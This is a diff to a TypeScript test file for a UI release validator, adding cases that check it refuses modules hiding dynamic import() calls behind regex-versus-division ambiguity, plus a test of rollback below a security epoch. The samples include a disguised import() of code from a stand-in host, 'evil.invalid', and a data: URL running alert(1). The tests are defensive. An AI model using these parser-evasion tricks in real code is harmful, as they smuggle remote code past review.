@@ -49,6 +49,14 @@ test("a release is refused for each unsafe or inconsistent file", () => {
     ["data specifier", page('import "data:text/javascript,alert(1)";\n'), /not a relative path/],
     ["bare specifier", page('export * from "cg-ui/kit/dom.js";\n'), /not a relative path/],
     ["import outside the release", page('import "../../../app.js";\n'), /not a module of this release/],
+    // A regular expression where only a parser can tell it from a division hides nothing.
+    ["import() behind a regex after a block", page('export const mount = () => {};\n{}\n/\'/; import("https://evil.invalid/" + globalThis.x); //\'\n'), /ambiguous/],
+    ["import() behind a regex after an if head", page("export const mount = () => {};\nif (globalThis.a) /'/.test(globalThis.b); import(globalThis.x); //'\n"), /string literal/],
+    ["import() behind a regex after a for await head", page("for await (const a of globalThis.b) /'/.test(a); import(globalThis.x); //'\n"), /string literal/],
+    ["import() behind a division after ++", page("let a = 1;\na++ / 2; import(globalThis.x); //\n"), /ambiguous/],
+    ["import() behind a division after of", page("let of = 4;\nof / 2; import(globalThis.x); //\n"), /ambiguous/],
+    ["import() behind a regex after export default", page("export default /'/; import(globalThis.x); //'\n"), /string literal/],
+    ["import() behind a regex in a spread typeof", page("export const a = [...typeof /'/]; import(globalThis.x); //'\n"), /string literal/],
     ["import of a missing module", page('import { a } from "./missing.js";\n'), /not a module of this release/],
     ["import of a stylesheet", page('import "../x.css";\n'), /not a module of this release/],
     ["missing style", uiReleaseFiles({ activity: [{ view: "x", styles: ["activity/none.css"] }] }), /missing style/],
@@ -101,6 +109,8 @@ test("module specifiers match a real parser's on every module in this repository
     if (nonLiteral) assert.throws(() => moduleSpecifiers(source), /string literal/, file);
     else assert.deepEqual(moduleSpecifiers(source).sort(), expected.sort(), file);
   }
+  // A division after a call or a property named like a statement keyword is still a division.
+  assert.deepEqual(moduleSpecifiers('const a = f(1) / 2; const b = c.if(1) / d.return / 3; import("./x.js");\n'), ["./x.js"]);
   // Text that only looks like an import is not one.
   assert.deepEqual(moduleSpecifiers('const a = { import: 1 }; a.import("x"); // import "y"\nconst s = "import(z)"; const r = /import("w")/;\nconst t = `${"import(q)"}`;\n'), []);
   assert.deepEqual(moduleSpecifiers('import from from "./f.js";\nimport { from } from "./g.js";\nexport { a as b } from "./h.js";\nexport * as n from "./i.js";\n'),
@@ -137,6 +147,22 @@ test("a raised security epoch drops older revisions, which then answer nothing",
   // No release at all is not a refusal.
   source.set({});
   assert.deepEqual(uiViewHealth(store, "s"), { session: "s", revision: null, api: UI_API_VERSION, epoch: 0 });
+});
+
+test("a rollback below a raised security epoch keeps serving the release it returns to", () => {
+  const before = uiReleaseFiles({ epoch: 0 });
+  const source = memorySource(before);
+  const store = createUiAssets({ anchorSource: source });
+  const a = store.current()!;
+  source.set(uiReleaseFiles({ epoch: 1, files: { ...fixtureModules, "activity/x.css": ".x{color:red}" } }));
+  const b = store.current()!;
+  assert.equal(store.file(a.revision, "release.json"), undefined, "the raised epoch revokes the older revision");
+  // The updater rolls the candidate back: the previous anchor is served again, whole.
+  source.set(before);
+  assert.equal(store.current()?.revision, a.revision);
+  assert.ok(store.file(a.revision, "release.json"));
+  assert.equal(store.epochOf(a.revision), 0);
+  assert.ok(store.file(b.revision, "release.json"), "a revision at or above the served epoch stays retained");
 });
 
 // A checkout whose dashboards the store serves from verified Git objects.
